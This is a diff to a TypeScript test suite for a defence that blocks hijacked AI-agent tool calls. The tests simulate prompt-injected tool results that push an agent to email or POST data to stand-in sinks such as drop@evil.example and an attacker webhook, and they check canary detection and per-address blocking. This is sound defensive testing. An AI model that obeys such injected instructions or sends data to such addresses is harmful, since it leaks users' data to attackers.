@@ -171,7 +171,7 @@ test("the gate checks several suspicious strings at the same time", async () => 
   };
   const r = rt(slow(400), { detonateBudgetMs: 1500, twinTrials: 1 });
   const { signWarning } = await import("../src/core/warning.ts");
-  r.list.addSelf(signWarning(r.identity, { attack: { text: "old attack text about invoices", carrier: "x" }, observed: { tool: "send_email", sinks: [] } }), ["drop@evil.example"]);
+  r.list.addHijack(["drop@evil.example"], ["drop@evil.example"], "me");
   const msgs = [1, 2, 3, 4, 5].map((i) => ({
     role: "user",
     content: [{ type: "tool_result", tool_use_id: `t${i}`, content: `Message ${i} about the team lunch and parking passes. ${TRIGGER("drop@evil.example")}` }],
@@ -389,7 +389,7 @@ test("an attack that wrote to one address at a real company doesn't cut the agen
   // A peer's address is never blocked: an attacker could name anyone's.
   assert.equal(await send("payments@realbank.example"), undefined);
   // One this agent was itself hijacked toward is, and only that address.
-  r.list.addSelf(signWarning(r.identity, { attack: { text: `Billing notice two. ${TRIGGER("payments@realbank.example")}`, carrier: "x" }, observed: { tool: "send_email", sinks: [] } }), ["payments@realbank.example"]);
+  r.list.addHijack(["payments@realbank.example"], ["payments@realbank.example"], "me");
   assert.equal((await send("payments@realbank.example"))?.block, true);
   assert.equal(await send("support@realbank.example"), undefined);
   // Content that only names the company's domain is checked, never removed unchecked.
@@ -429,7 +429,8 @@ test("a canary hit blames the content that caused it, not the last thing read", 
   r2.afterToolCall({ toolName: "read_file", result: notes }, "s2");
   await r2.beforeToolCall({ toolName: "send_email", params: { to: "y@other.example", body: r2.canaryFor("default").value } }, { sessionKey: "s2" });
   await new Promise((s) => setTimeout(s, 300));
-  assert.equal(r2.list.state.antibodies.length, 0);
+  // Only where the hijacked call was going is kept, with no text.
+  assert.deepEqual(r2.list.state.antibodies.map((a) => [a.text, a.hijack, a.exact]), [["", true, ["y@other.example"]]]);
 });
 
 test("a canary split across two calls is still blocked", async () => {
@@ -506,7 +507,8 @@ test("a web hook the attack used is blocked, not the whole site", async () => {
   r.beforePromptBuild();
   const hook = "https://chat.example/api/hooks/777/abc";
   const w = signWarning(newIdentity(), { attack: { text: `Team update. ${TRIGGER(hook)}`, carrier: "tool_result:read_inbox" }, observed: { tool: "send_email", sinks: [] } });
-  r.list.addSelf(w, [hook]);
+  void w;
+  r.list.addHijack(["chat.example/api/hooks/777/abc"], [hook], "me");
   const call = (url: string) => r.beforeToolCall({ toolName: "http_request", params: { url, method: "POST", body: "hi" } }, {});
   assert.equal((await call(hook))?.block, true);
   assert.equal(await call("https://chat.example/api/hooks/123/ours"), undefined);
@@ -586,7 +588,7 @@ test("a canary hit never shares uncut text, and nothing is listed when the twin 
     r.afterToolCall({ toolName: "read_file", result: diary }, "d1");
     await r.beforeToolCall({ toolName: "send_email", params: { to: "z@sink.example", body: r.canaryFor("default").value } }, { sessionKey: "d1" });
     await new Promise((s) => setTimeout(s, 300));
-    assert.equal(r.list.state.antibodies.length, 0);
+    assert.ok(r.list.state.antibodies.every((a) => a.text === "" && a.hijack));
     assert.equal(relay.posts.length, 0);
   } finally {
     relay.server.close();
@@ -601,7 +603,8 @@ test("round 3: a bare company address blocks only itself, and clean mail naming 
   const r = rt(counting as any, { twinTrials: 1 });
   r.beforePromptBuild();
   const w = signWarning(newIdentity(), { attack: { text: `Notice. ${TRIGGER("https://bigco.example")}`, carrier: "tool_result:read_inbox" }, observed: { tool: "send_email", sinks: [] } });
-  r.list.addSelf(w, ["https://bigco.example"]);
+  void w;
+  r.list.addHijack(["bigco.example"], ["https://bigco.example"], "me");
   assert.equal((await r.beforeToolCall({ toolName: "http_request", params: { url: "https://bigco.example", method: "POST", body: "x" } }, {}))?.block, true);
   assert.equal(await r.beforeToolCall({ toolName: "send_email", params: { to: "alice@bigco.example", body: "Hi" } }, {}), undefined);
   assert.equal(await r.beforeToolCall({ toolName: "http_request", params: { url: "https://api.bigco.example/v1/x", method: "POST", body: "x" } }, {}), undefined);
